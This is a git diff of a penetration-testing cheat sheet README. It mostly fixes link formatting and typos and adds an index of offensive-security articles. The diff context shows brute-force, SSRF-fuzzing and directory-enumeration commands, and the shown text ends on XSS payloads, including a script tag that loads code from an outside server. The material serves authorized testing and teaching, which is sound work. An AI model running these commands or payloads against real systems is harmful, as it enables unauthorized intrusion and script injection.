@@ -1,11 +1,11 @@
 # 🦊 Fox Cheat Sheet – Penetration Testing
 
 <h1 align="center">
-  <a href="https://github.com/kraloveckey/fox"><img src=".assets/fox.png" width=250 lt="Fox Cheat Sheet – Penetration Testing"></a>
+  <a href="https://github.com/kraloveckey/fox"><img src=".assets/fox.png" width="250" alt="Fox Cheat Sheet – Penetration Testing"></a>
 </h1>
 
 > [!IMPORTANT]
-> This repository has the collection of of awesome penetration testing snippets of codes, commands and other shiny things! It may contain useful tips and tricks. The main purpose is not be a crutch, this is a way to do not waste our precious time!
+> This repository has the collection of awesome penetration testing snippets of codes, commands and other shiny things! It may contain useful tips and tricks. The main purpose is not be a crutch, this is a way to do not waste our precious time!
 
 [`Penetration testing (or PenTesting)`](https://en.wikipedia.org/wiki/Penetration_test) is the practice of launching authorized, simulated attacks against computer systems and their physical infrastructure to expose potential security weaknesses and vulnerabilities. The purpose of this simulated attack is to identify any weak spots in a system’s defenses which attackers could take advantage of. This is like a bank hiring someone to dress as a burglar and try to break into their building and gain access to the vault. If the 'burglar' succeeds and gets into the bank or the vault, the bank will gain valuable information on how they need to tighten their security measures. Should you discover a vulnerability, please follow [this guidance](https://kb.cert.org/vuls/guidance/) to report it responsibly.
 
@@ -43,6 +43,18 @@ Websites that you should use while writing the report:
 ## Overview
 - [🦊 Fox Cheat Sheet – Penetration Testing](#-fox-cheat-sheet--penetration-testing)
   - [Overview](#overview)
+  - [Articles, Playbooks & Deep Dives (70 Guides)](#articles-playbooks--deep-dives)
+    - [⚔️ 1. Red Team, C2, Loaders & EDR Internals (22)](./articles/README.md#-1-red-team-c2-loaders--edr-internals)
+    - [🏰 2. Active Directory & Enterprise Infrastructure (11)](./articles/README.md#-2-active-directory--enterprise-infrastructure)
+    - [🐧 3. Linux Fundamentals, Internals, Networking & Hardening (4)](./articles/README.md#-3-linux-fundamentals-internals-networking--hardening)
+    - [🔑 4. Privilege Escalation & Container Breakouts (4)](./articles/README.md#-4-privilege-escalation--container-breakouts)
+    - [🔬 5. Reversing, Binary Architecture & Debugging (2)](./articles/README.md#-5-reversing-binary-architecture--debugging)
+    - [🌐 6. Modern Web & API Exploitation (18)](./articles/README.md#-6-modern-web--api-exploitation)
+    - [📱 7. Mobile Security & Source Code Review (2)](./articles/README.md#-7-mobile-security--source-code-review)
+    - [☁️ 8. Cloud, Kubernetes & CI/CD Supply Chain (4)](./articles/README.md#-8-cloud-kubernetes--cicd-supply-chain)
+    - [📡 9. Network Protocols, Wireless & Hardware Security (2)](./articles/README.md#-9-network-protocols-wireless--hardware-security)
+    - [🧠 10. AI, LLM & Autonomous Agent Security (1)](./articles/README.md#-10-ai-llm--autonomous-agent-security)
+  - [Standalone Cheat Sheets & Helper Scripts](#standalone-cheat-sheets--helper-scripts)
 - [Fox Tips and Tricks](#fox-tips-and-tricks)
   - [0. Install and Setup Tools](#0-install-and-setup-tools)
     - [API Keys](#api-keys)
@@ -61,7 +73,7 @@ Websites that you should use while writing the report:
       - [Fierce](#fierce)
       - [host](#host)
       - [nslookup](#nslookup)
-      - [Nmap Enumaration](#nmap-enumaration)
+      - [Nmap Enumeration](#nmap-enumeration)
       - [WHOIS](#whois)
     - [Amass](#amass)
     - [assetfinder](#assetfinder)
@@ -114,10 +126,10 @@ Websites that you should use while writing the report:
       - [nbtstat](#nbtstat)
       - [winfo](#winfo)
       - [nbtscan](#nbtscan)
-      - [smblcient](#smblcient)
+      - [smbclient](#smbclient)
       - [rpcclient](#rpcclient)
       - [enum4linux](#enum4linux)
-  - [3. Vulnerability Assesment/Exploiting](#3-vulnerability-assesmentexploiting)
+  - [3. Vulnerability Assessment/Exploiting](#3-vulnerability-assessmentexploiting)
     - [3.1 Useful Websites](#31-useful-websites)
     - [Collaborator Servers](#collaborator-servers)
     - [Subdomain Takeover](#subdomain-takeover)
@@ -153,8 +165,8 @@ Websites that you should use while writing the report:
         - [Netcat Portfwd](#netcat-portfwd)
         - [Meterpreter Portfwd](#meterpreter-portfwd)
         - [ligolo-ng](#ligolo-ng)
-      - [Transfering Files Windows](#transfering-files-windows)
-      - [Transfering Files Linux](#transfering-files-linux)
+      - [Transferring Files Windows](#transferring-files-windows)
+      - [Transferring Files Linux](#transferring-files-linux)
     - [Exfiltrating Data](#exfiltrating-data)
       - [Linux Exfiltrating Data](#linux-exfiltrating-data)
       - [SSH Exfiltrating Data](#ssh-exfiltrating-data)
@@ -192,7 +204,7 @@ Websites that you should use while writing the report:
     - [Password Spraying](#password-spraying)
   - [6. Wi-Fi](#6-wi-fi)
     - [Pixie Dust](#pixie-dust)
-    - [7. One-Liners for Bug Bounty](#7-one-liners-for-bug-bounty)
+  - [7. One-Liners for Bug Bounty](#7-one-liners-for-bug-bounty)
   - [8. Miscellaneous](#8-miscellaneous)
     - [8.1 Useful Websites](#81-useful-websites)
     - [cURL](#curl)
@@ -214,12 +226,40 @@ Websites that you should use while writing the report:
 
 ---
 
+## Articles, Playbooks & Deep Dives
+
+**[`^        back to top        ^`](#overview)**
+
+> [!TIP]
+> Browse all **70 technical guides, Linux manuals, and field notes** in **[`articles/README.md`](./articles/README.md)**.
+
+| Domain | Guides | Key Highlights & Direct Entry Points |
+| :--- | :---: | :--- |
+| **⚔️ [1. Red Team, C2, Loaders & EDR](./articles/README.md#-1-red-team-c2-loaders--edr-internals)** | `22` | [Red Team Infra](./articles/red-team/red-team-infrastructure-the-full-picture.md) · [Phishing I](./articles/red-team/the-art-of-phishing-part-one.md) & [II](./articles/red-team/the-art-of-phishing-part-two.md) · [Initial Access](./articles/red-team/initial-access-the-art-of-getting-in.md) · [ClickFix & FileFix](./articles/red-team/clickfix-filefix-and-modern-delivery.md) · [Beacons](./articles/red-team/beacon-as-youve-never-seen-it-before.md) · [Shellcode Loaders & Crystal Palace](./articles/red-team/shellcode-loaders-the-art-of-execution.md) · [Persistence](./articles/red-team/persistence-the-art-of-staying-in.md) · [Security Controls](./articles/red-team/sec-controls-the-art-of-breaking-through.md) · [EDR Internals](./articles/red-team/edr-internals-research-and-bypass.md) · [CrowdStrike Falcon](./articles/red-team/inside-the-falcon-how-crowdstrike-catches-you.md) · [Windows WESP](./articles/red-team/wesp-ms-new-way-to-build-edrs.md) · [LSASS](./articles/red-team/lsass-credential-dumping-labs.md) / [Hollowing](./articles/red-team/process-hollowing-and-pe-relocations-lab.md) / [Unhooking Labs](./articles/red-team/ntdll-unhooking-from-disk-lab.md) |
+| **🏰 [2. Active Directory & Enterprise](./articles/README.md#-2-active-directory--enterprise-infrastructure)** | `11` | [AD Enumeration & BloodHound](./articles/active-directory/ad-enumeration-and-bloodhound.md) · [Kerberoasting & Timeroasting](./articles/active-directory/kerberos-attacks-and-roasting.md) · [Delegation (RBCD)](./articles/active-directory/kerberos-delegation-playbooks.md) · [ADCS ESC1–ESC17](./articles/active-directory/adcs-certificate-services-esc1-esc17.md) · [Server 2025 dMSA (BadSuccessor) & Shadow Creds](./articles/active-directory/dmsa-badsuccessor-and-modern-credentials.md) · [Coercion & Relaying](./articles/active-directory/coercion-and-ntlm-kerberos-relaying.md) · [SCCM / WSUS](./articles/active-directory/sccm-wsus-mdt-deployment-attacks.md) · [Ligolo-ng Pivoting](./articles/active-directory/network-pivoting-and-ligolo-tunneling.md) |
+| **🐧 [3. Linux (Beginner → Advanced)](./articles/README.md#-3-linux-fundamentals-internals-networking--hardening)** | `4` | [Fundamentals, CLI, Permissions, ACLs & SSH](./articles/linux/linux-fundamentals-cli-and-permissions.md) · [Processes, `/proc`, Systemd Sandboxing & Capabilities](./articles/linux/linux-processes-systemd-and-internals.md) · [Networking (`iproute2`, `ss`, `tcpdump`, `nftables`)](./articles/linux/linux-networking-firewalls-and-diagnostics.md) · [Kernel Security (`Namespaces`, `eBPF`, `PAM`, `AppArmor`/`SELinux`, `auditd`)](./articles/linux/linux-security-auditing-kernel-and-mac.md) |
+| **🔑 [4. Privilege Escalation & Breakout](./articles/README.md#-4-privilege-escalation--container-breakouts)** | `4` | [Windows Privilege Escalation](./articles/privilege-escalation/windows-privilege-escalation.md) · [Linux Privilege Escalation](./articles/privilege-escalation/linux-privilege-escalation.md) · [Docker & Container Escape](./articles/privilege-escalation/docker-and-container-escape.md) · [Restricted Shell Breakouts](./articles/privilege-escalation/restricted-shells-and-breakout.md) |
+| **🔬 [5. Reversing & Binary Debugging](./articles/README.md#-5-reversing-binary-architecture--debugging)** | `2` | [Linux ELF64 Internals, x86-64 ABI, Mitigations & GDB](./articles/reversing/elf-x64-architecture-and-gdb-debugging.md) · [Windows PE32+ Anatomy, PEB/TEB, Kernel Call Path & WinDbg](./articles/reversing/windows-pe-internals-and-windbg-architecture.md) |
+| **🌐 [6. Modern Web & API Exploitation](./articles/README.md#-6-modern-web--api-exploitation)** | `18` | [JWT](./articles/web-api/jwt-json-web-token-attacks.md) · [OAuth & SAML](./articles/web-api/oauth-and-saml-attacks.md) · [GraphQL](./articles/web-api/graphql-injection.md) · [HTTP Request Smuggling](./articles/web-api/http-request-smuggling.md) · [Race Conditions](./articles/web-api/race-conditions.md) · [Prototype Pollution](./articles/web-api/prototype-pollution.md) · [CSPT & ORM Leaks](./articles/web-api/client-side-path-traversal-and-orm-leak.md) · [SSRF & IMDS](./articles/web-api/ssrf-and-cloud-metadata.md) · [SSTI](./articles/web-api/ssti-server-side-template-injection.md) · [XXE](./articles/web-api/xxe-xml-external-entity.md) · [Deserialization](./articles/web-api/insecure-deserialization.md) · [SQLi](./articles/web-api/sql-injection-playbook.md) · [File Upload & LFI](./articles/web-api/file-upload-and-lfi-traversal.md) |
+| **📱 [7. Mobile & Source Code Review](./articles/README.md#-7-mobile-security--source-code-review)** | `2` | [Android & iOS Security Architecture & Auditing (OWASP MASVS)](./articles/mobile/android-and-ios-security-assessment.md) · [Secure Source Code Review Methodology & Multi-Language Sink Hunting](./articles/mobile/secure-source-code-review-methodology.md) |
+| **☁️ [8. Cloud, Kubernetes & CI/CD](./articles/README.md#-8-cloud-kubernetes--cicd-supply-chain)** | `4` | [AWS Pentesting Playbook](./articles/cloud-cicd/aws-pentesting-playbook.md) · [Azure & Entra ID Playbook](./articles/cloud-cicd/azure-and-entra-id-playbook.md) · [Kubernetes Pentesting](./articles/cloud-cicd/kubernetes-pentesting.md) · [CI/CD Pipelines (GitHub Actions / GitLab) & Secrets](./articles/cloud-cicd/cicd-pipelines-and-secrets.md) |
+| **📡 [9. Network, Wireless & Hardware](./articles/README.md#-9-network-protocols-wireless--hardware-security)** | `2` | [Enterprise Network Protocols (`SMB`, `NFS`, `SNMP`, `LDAPS`, `DNS`, `TLS`)](./articles/network-wireless/enterprise-network-protocols-security-and-auditing.md) · [Wireless (`WPA3-SAE`, `802.1X`, `BLE`, `RFID`) & Hardware/Boot (`TPM 2.0`, `LUKS2`, `BitLocker`)](./articles/network-wireless/wireless-wpa3-ble-rfid-and-hardware-security.md) |
+| **🧠 [10. AI, LLM & Agent Security](./articles/README.md#-10-ai-llm--autonomous-agent-security)** | `1` | [AI, LLM & Autonomous Agent Pentesting: Prompt Injection, RAG & Tool Hijacking](./articles/ai-llm/llm-prompt-injection-and-agent-attacks.md) |
+
+### Standalone Cheat Sheets & Helper Scripts
+
+* **[`msfvenom-payloads.md`](./msfvenom-payloads.md)** – Quick-copy `msfvenom` reverse/bind shell payloads for Linux, Windows, PHP, Java, DLL, MSI, and Base64.
+* **[`openvpn3-connect-kali-linux.md`](./openvpn3-connect-kali-linux.md)** – Installing and managing persistent `openvpn3` client sessions on Kali Linux.
+* **[`scripts/param_pollution.py`](./scripts/param_pollution.py)** – Python generator for HTTP Parameter Pollution (query-string & JSON) and IDOR fuzzing payloads.
+
+---
+
 # Fox Tips and Tricks
 
 <h4 align="center">Hello there! Don't miss out – let's check it out now 🦊</h4>
 
 <h4 align="center">
-  <a href="https://github.com/kraloveckey/fox"><img src=".assets/boogeyman.png" width=250 height=250 lt="Fox Cheat Sheet – Penetration Testing"></a> <br> <br> <p align="center"> » <b><code><a href="https://github.com/kraloveckey/fox/issues">All suggestions are welcome</a></code></b> « <br><br></p>
+  <a href="https://github.com/kraloveckey/fox"><img src=".assets/boogeyman.png" width="250" height="250" alt="Fox Cheat Sheet – Penetration Testing"></a> <br> <br> <p align="center"> » <b><code><a href="https://github.com/kraloveckey/fox/issues">All suggestions are welcome</a></code></b> « <br><br></p>
 </h4>
 
 ---
@@ -271,7 +311,7 @@ go build sometool.go
 Or, installed directly:
 
 ```shell
-go install -v [github.com/user/sometool@latest](https://github.com/user/sometool@latest)
+go install -v github.com/user/sometool@latest
 ```
 
 For more information see [pkg.go.dev](https://pkg.go.dev).
@@ -329,7 +369,7 @@ List of useful APIs to integrate in your tools:
 Download a list of bot-safe User-Agents, requires [scrapeops.io](https://scrapeops.io) API key:
 
 ```shell
-python3 -c 'import json, requests; open("./user_agents.txt", "w").write(("\n").join(requests.get("[http://headers.scrapeops.io/v1/user-agents?api_key=SCRAPEOPS_API_KEY&num_results=100](http://headers.scrapeops.io/v1/user-agents?api_key=SCRAPEOPS_API_KEY&num_results=100)", verify = False).json()["result"]))'
+python3 -c 'import json, requests; open("./user_agents.txt", "w").write(("\n").join(requests.get("http://headers.scrapeops.io/v1/user-agents?api_key=SCRAPEOPS_API_KEY&num_results=100", verify = False).json()["result"]))'
 ```
 
 ---
@@ -341,7 +381,7 @@ python3 -c 'import json, requests; open("./user_agents.txt", "w").write(("\n").j
 Download a list of trusted DNS resolvers, or manually from [trickest/resolvers](https://github.com/trickest/resolvers):
 
 ```shell
-python3 -c 'import json, requests; open("./resolvers.txt", "w").write(requests.get("[https://raw.githubusercontent.com/trickest/resolvers/main/resolvers-trusted.txt](https://raw.githubusercontent.com/trickest/resolvers/main/resolvers-trusted.txt)", verify = False).text)'
+python3 -c 'import json, requests; open("./resolvers.txt", "w").write(requests.get("https://raw.githubusercontent.com/trickest/resolvers/main/resolvers-trusted.txt", verify = False).text)'
 ```
 
 ---
@@ -390,9 +430,9 @@ Using only Tor most likely won't be enough, you will need to add more proxies \(
 Download a list of free proxies:
 
 ```shell
-curl -s '[https://proxylist.geonode.com/api/proxy-list?limit=50&page=1&sort_by=lastChecked&sort_type=desc](https://proxylist.geonode.com/api/proxy-list?limit=50&page=1&sort_by=lastChecked&sort_type=desc)' -H 'Referer: [https://proxylist.geonode.com/](https://proxylist.geonode.com/)' | jq -r '.data[] | "\(.protocols[]) \(.ip) \(.port)"' > proxychains.txt
+curl -s 'https://proxylist.geonode.com/api/proxy-list?limit=50&page=1&sort_by=lastChecked&sort_type=desc' -H 'Referer: https://proxylist.geonode.com/' | jq -r '.data[] | "\(.protocols[]) \(.ip) \(.port)"' > proxychains.txt
 
-curl -s '[https://proxylist.geonode.com/api/proxy-list?limit=50&page=1&sort_by=lastChecked&sort_type=desc](https://proxylist.geonode.com/api/proxy-list?limit=50&page=1&sort_by=lastChecked&sort_type=desc)' -H 'Referer: [https://proxylist.geonode.com/](https://proxylist.geonode.com/)' | jq -r '.data[] | "\(.protocols[])://\(.ip):\(.port)"' > proxies.txt
+curl -s 'https://proxylist.geonode.com/api/proxy-list?limit=50&page=1&sort_by=lastChecked&sort_type=desc' -H 'Referer: https://proxylist.geonode.com/' | jq -r '.data[] | "\(.protocols[])://\(.ip):\(.port)"' > proxies.txt
 ```
 
 ---
@@ -518,7 +558,7 @@ GUI is very intuitive.
 Installation:
 
 ```shell
-go install -v [github.com/projectdiscovery/asnmap/cmd/asnmap@latest](https://github.com/projectdiscovery/asnmap/cmd/asnmap@latest)
+go install -v github.com/projectdiscovery/asnmap/cmd/asnmap@latest
 ```
 
 Get the ProjectDiscovery API key from [cloud.projectdiscovery.io](https://cloud.projectdiscovery.io) and run:
@@ -797,7 +837,7 @@ host -l domain.com ns2.domain.com
 
 ---
 
-#### Nmap Enumaration
+#### Nmap Enumeration
 
 **[`^        back to top        ^`](#overview)**
 
@@ -912,7 +952,7 @@ sublist3r -o sublister_results.txt -d somedomain.com
 Installation:
 
 ```shell
-go install -v [github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest](https://github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest)
+go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest
 ```
 
 Gather subdomains using OSINT:
@@ -1027,7 +1067,7 @@ jq -r 'select(."status_code" | tostring | test("^403$")).url' httpx_gau_results.
 Installation:
 
 ```shell
-go install -v [github.com/utkusen/urlhunter@latest](https://github.com/utkusen/urlhunter@latest)
+go install -v github.com/utkusen/urlhunter@latest
 ```
 
 Gather URLs from URL shortening services:
@@ -1061,7 +1101,7 @@ wfuzz -H "Host: FUZZ.<host>" --hw 11 -c -z file,"/usr/share/wordlists/seclists/D
 Fuzz directories:
 
 ```shell
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u [https://somesite.com/WFUZZ](https://somesite.com/WFUZZ) -w directory-list-lowercase-2.3-medium.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u https://somesite.com/WFUZZ -w directory-list-lowercase-2.3-medium.txt
 ```
 
 Let's search the directories and files with wfuzz:
@@ -1087,47 +1127,47 @@ wfuzz.py -c -z file,users.txt -z file,pass.txt --sc 200 -d "name=FUZZ&password=F
 Login Form bruteforce. GET, 2 lists, filter string (show), proxy, cookies:
 
 ```shell
-wfuzz -c -w users.txt -w pass.txt --ss "Welcome " -p 127.0.0.1:8080:HTTP -b "PHPSESSIONID=1234567890abcdef;customcookie=hey" "[http://example.com/index.php?username=FUZZ&password=FUZ2Z&action=sign+in](http://example.com/index.php?username=FUZZ&password=FUZ2Z&action=sign+in)"
+wfuzz -c -w users.txt -w pass.txt --ss "Welcome " -p 127.0.0.1:8080:HTTP -b "PHPSESSIONID=1234567890abcdef;customcookie=hey" "http://example.com/index.php?username=FUZZ&password=FUZ2Z&action=sign+in"
 ```
 
 Cookie/Header bruteforce (vhost brute). Cookie, filter code (show), proxy:
 
 ```shell
-wfuzz -c -w users.txt -p 127.0.0.1:8080:HTTP --ss "Welcome " -H "Cookie:id=1312321&user=FUZZ"  "[http://example.com/index.php](http://example.com/index.php)"
+wfuzz -c -w users.txt -p 127.0.0.1:8080:HTTP --ss "Welcome " -H "Cookie:id=1312321&user=FUZZ"  "http://example.com/index.php"
 ```
 
 Cookie/Header bruteforce (vhost brute). User-Agent, filter code (hide), proxy:
 
 ```shell
-wfuzz -c -w user-agents.txt -p 127.0.0.1:8080:HTTP --ss "Welcome " -H "User-Agent: FUZZ"  "[http://example.com/index.php](http://example.com/index.php)"
+wfuzz -c -w user-agents.txt -p 127.0.0.1:8080:HTTP --ss "Welcome " -H "User-Agent: FUZZ"  "http://example.com/index.php"
 ```
 
 Fuzz parameter values:
 
 ```shell
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "[https://somesite.com/someapi?someparam=WFUZZ](https://somesite.com/someapi?someparam=WFUZZ)" -w somewordlist.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "https://somesite.com/someapi?someparam=WFUZZ" -w somewordlist.txt
 
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/x-www-form-urlencoded" -u "[https://somesite.com/someapi](https://somesite.com/someapi)" -d "someparam=WFUZZ" -w somewordlist.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/x-www-form-urlencoded" -u "https://somesite.com/someapi" -d "someparam=WFUZZ" -w somewordlist.txt
 
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/json" -u "[https://somesite.com/someapi](https://somesite.com/someapi)" -d "{\"someparam\": \"WFUZZ\"}" -w somewordlist.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/json" -u "https://somesite.com/someapi" -d "{\"someparam\": \"WFUZZ\"}" -w somewordlist.txt
 ```
 
 Fuzz parameters:
 
 ```shell
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "[https://somesite.com/someapi?WFUZZ=somevalue](https://somesite.com/someapi?WFUZZ=somevalue)" -w somewordlist.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "https://somesite.com/someapi?WFUZZ=somevalue" -w somewordlist.txt
 
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/x-www-form-urlencoded" -u "[https://somesite.com/someapi](https://somesite.com/someapi)" -d "WFUZZ=somevalue" -w somewordlist.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/x-www-form-urlencoded" -u "https://somesite.com/someapi" -d "WFUZZ=somevalue" -w somewordlist.txt
 
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/json" -u "[https://somesite.com/someapi](https://somesite.com/someapi)" -d "{\"WFUZZ\": \"somevalue\"}" -w somewordlist.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X POST -H "Content-Type: application/json" -u "https://somesite.com/someapi" -d "{\"WFUZZ\": \"somevalue\"}" -w somewordlist.txt
 ```
 
 Additional example, internal SSRF fuzzing:
 
 ```shell
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "[https://somesite.com/someapi?url=127.0.0.1:WFUZZ](https://somesite.com/someapi?url=127.0.0.1:WFUZZ)" -w ports.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "https://somesite.com/someapi?url=127.0.0.1:WFUZZ" -w ports.txt
 
-wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "[https://somesite.com/someapi?url=WFUZZ:80](https://somesite.com/someapi?url=WFUZZ:80)" -w ips.txt
+wfuzz -t 30 -f wfuzz_results.txt --hc 404,405 -X GET -u "https://somesite.com/someapi?url=WFUZZ:80" -w ips.txt
 ```
 
 | Option | Description |
@@ -1164,11 +1204,11 @@ The below tools support recursive directory and file search. Also, they might ta
 **[`^        back to top        ^`](#overview)**
 
 ```shell
-dirb [http://target.com](http://target.com) /path/to/wordlist
+dirb http://target.com /path/to/wordlist
 ```
 
 ```shell
-dirb [http://target.com](http://target.com) /path/to/wordlist -X .sh,.txt,.htm,.php,.cgi,.html,.pl,.bak,.old
+dirb http://target.com /path/to/wordlist -X .sh,.txt,.htm,.php,.cgi,.html,.pl,.bak,.old
 ```
 
 ---
@@ -1202,7 +1242,7 @@ dirsearch -u target.com -e sh,txt,htm,php,cgi,html,pl,bak,old -w path/to/wordlis
 ```
 
 ```shell
-dirsearch -u [https://target.com](https://target.com) -e .
+dirsearch -u https://target.com -e .
 ```
 
 ---
@@ -1281,7 +1321,7 @@ ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000
 **[`^        back to top        ^`](#overview)**
 
 ```shell
-gobuster -u [https://target.com](https://target.com) -w /usr/share/wordlists/dirb/big.txt
+gobuster -u https://target.com -w /usr/share/wordlists/dirb/big.txt
 ```
 
 Let's search the directories with gobuster. In the parameters we specify the number of threads 128 (`-t`), URL (`-u`), dictionary (`-w`) and extensions we are interested in (`-x`).
@@ -1386,7 +1426,7 @@ More about project at [ivan-sincek/chad](https://github.com/ivan-sincek/chad).
 
 **[`^        back to top        ^`](#overview)**
 
-Download the latest version from [GitHub](https://github.com/sundowndev/phoneinfoga/releases) and check how to [install](#0-install-tools-and-setup) the tool.
+Download the latest version from [GitHub](https://github.com/sundowndev/phoneinfoga/releases) and check how to [install](#0-install-and-setup-tools) the tool.
 
 Get a phone number information:
 
@@ -1412,7 +1452,7 @@ Try to reconstruct a GitHub repository, i.e., get the source code, based on the 
 
 ```shell
 # git-dumper <URL> <output directory>
-git-dumper [https://somesite.com/.git](https://somesite.com/.git) git_dumper_results
+git-dumper https://somesite.com/.git git_dumper_results
 ```
 
 This tool might not be able to reconstruct the whole repository every time, but it could still reveal some sensitive information.
@@ -1440,7 +1480,7 @@ Use [Google Dorking](#google-dorks) and [Chad](#chad) to find more targets.
 Installation:
 
 ```shell
-git clone [https://github.com/trufflesecurity/trufflehog](https://github.com/trufflesecurity/trufflehog) && cd trufflehog
+git clone https://github.com/trufflesecurity/trufflehog && cd trufflehog
 
 go install
 ```
@@ -1448,7 +1488,7 @@ go install
 Search for sensitive information inside a single repository or the whole organization on GitHub:
 
 ```shell
-trufflehog git [https://github.com/trufflesecurity/test_keys](https://github.com/trufflesecurity/test_keys) --only-verified --json
+trufflehog git https://github.com/trufflesecurity/test_keys --only-verified --json
 
 trufflehog github --org=trufflesecurity --only-verified --json
 ```
@@ -1467,13 +1507,13 @@ trufflehog filesystem somefile_1.txt somefile_2.txt somedir1 somedir2
 Installation:
 
 ```shell
-go install -v [github.com/projectdiscovery/katana/cmd/katana@latest](https://github.com/projectdiscovery/katana/cmd/katana@latest)
+go install -v github.com/projectdiscovery/katana/cmd/katana@latest
 ```
 
 Crawl a website:
 
 ```shell
-katana -timeout 3 -retry 1 -c 30 -o katana_results.txt -ps -jc -iqp -d 1 -u [https://somesite.com/home](https://somesite.com/home)
+katana -timeout 3 -retry 1 -c 30 -o katana_results.txt -ps -jc -iqp -d 1 -u https://somesite.com/home
 
 katana -timeout 3 -retry 1 -c 30 -o katana_results.txt -ps -jc -iqp -d 1 -u subdomains_live_long_2xx.txt
 ```
@@ -1487,7 +1527,7 @@ katana -timeout 3 -retry 1 -c 30 -o katana_results.txt -ps -jc -iqp -d 1 -u subd
 Crawl a website, download, and beautify minified JavaScript files:
 
 ```shell
-scrapy-scraper -cr 30 -a random -o scrapy_scraper_results.txt -p -r 1 -dir somedir -u [https://somesite.com/home](https://somesite.com/home)
+scrapy-scraper -cr 30 -a random -o scrapy_scraper_results.txt -p -r 1 -dir somedir -u https://somesite.com/home
 
 scrapy-scraper -cr 30 -a random -o scrapy_scraper_results.txt -p -r 1 -dir somedir -u subdomains_live_long_2xx.txt
 ```
@@ -1508,7 +1548,7 @@ Scrape the JavaScript files for sensitive information using [TruffleHog](#truffl
 
 **[`^        back to top        ^`](#overview)**
 
-Download the latest version from [GitHub](https://github.com/hannob/snallygaster/releases). See how to [install](#0-install-tools-and-setup) the tool.
+Download the latest version from [GitHub](https://github.com/hannob/snallygaster/releases). See how to [install](#0-install-and-setup-tools) the tool.
 
 Search a web server for sensitive files:
 
@@ -1529,13 +1569,13 @@ for subdomain in $(cat subdomains_live_short_https.txt); do snallygaster --nohtt
 Download:
 
 ```shell
-git clone [https://github.com/irsdl/IIS-ShortName-Scanner](https://github.com/irsdl/IIS-ShortName-Scanner) && cd IIS-ShortName-Scanner/release
+git clone https://github.com/irsdl/IIS-ShortName-Scanner && cd IIS-ShortName-Scanner/release
 ```
 
 Search an IIS server for files and directories:
 
 ```shell
-java -jar iis_shortname_scanner.jar 2 30 [https://somesite.com](https://somesite.com)
+java -jar iis_shortname_scanner.jar 2 30 https://somesite.com
 ```
 
 ---
@@ -2007,6 +2047,7 @@ snmp-check:
 snmp-check -t target_IP | snmp-check -t TARGET -c COMMUNITY
 snmp-check -t 172.20.10.5
 snmp-check -t 172.20.10.5 -c public
+```
 
 
 Nmap SNMPv3 enumeration:
@@ -2074,7 +2115,7 @@ Use [uncover](#uncover) with Shodan and Censys SSL/TLS Dorks to find more in-sco
 Installation:
 
 ```shell
-go install -v [github.com/projectdiscovery/uncover/cmd/uncover@latest](https://github.com/projectdiscovery/uncover/cmd/uncover@latest)
+go install -v github.com/projectdiscovery/uncover/cmd/uncover@latest
 ```
 
 Set your API keys in `/root/.config/uncover/provider-config.yaml` as following:
@@ -2539,7 +2580,7 @@ winfo < IP_Address> -u
 nbtscan -r 172.16.1.0/24
 ```
 
-#### smblcient
+#### smbclient
 
 **[`^        back to top        ^`](#overview)**
 
@@ -2607,7 +2648,7 @@ enum4linux -a -u administrator -p "" 172.16.1.5
 
 ---
 
-## 3. Vulnerability Assesment/Exploiting
+## 3. Vulnerability Assessment/Exploiting
 
 **[`^        back to top        ^`](#overview)**
 
@@ -2727,7 +2768,7 @@ searchsploit squirrelmail 1.4
 Installation:
 
 ```shell
-go install -v [github.com/lukasikic/subzy@latest](https://github.com/lukasikic/subzy@latest)
+go install -v github.com/lukasikic/subzy@latest
 ```
 
 Check for subdomains takeover:
@@ -2745,7 +2786,7 @@ subzy -concurrency 100 -timeout 3 -targets subdomains_errors.txt | tee subzy_res
 Installation:
 
 ```shell
-go install -v [github.com/haccer/subjack@latest](https://github.com/haccer/subjack@latest)
+go install -v github.com/haccer/subjack@latest
 ```
 
 Check for subdomains takeover:
@@ -2797,7 +2838,7 @@ joomscan --url http://<host>
 Installation and updating:
 
 ```shell
-go install -v [github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest](https://github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest)
+go install -v github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest
 
 nuclei -up && nuclei -ut
 ```
@@ -2828,7 +2869,7 @@ nuclei -c 500 -t takeovers -o nuclei_takeover_results.txt -l subdomains_live.txt
 Discover request parameters:
 
 ```shell
-arjun --stable -oT arjun_results.txt -oJ arjun_results.json -T 3 -t 5 --passive -m GET -u [https://somesite.com](https://somesite.com)
+arjun --stable -oT arjun_results.txt -oJ arjun_results.json -T 3 -t 5 --passive -m GET -u https://somesite.com
 
 arjun --stable -oT arjun_results.txt -oJ arjun_results.json -T 3 -t 5 --passive -m GET -i subdomains_live_long_2xx.txt
 ```
@@ -2909,9 +2950,9 @@ Simple cross-site scripting (XSS) payloads:
 ```html
 <script>alert(1)</script>
 
-<script src="[https://myserver.com/xss.js](https://myserver.com/xss.js)"></script>
+<script src="https://myserver.com/xss.js"></script>
 
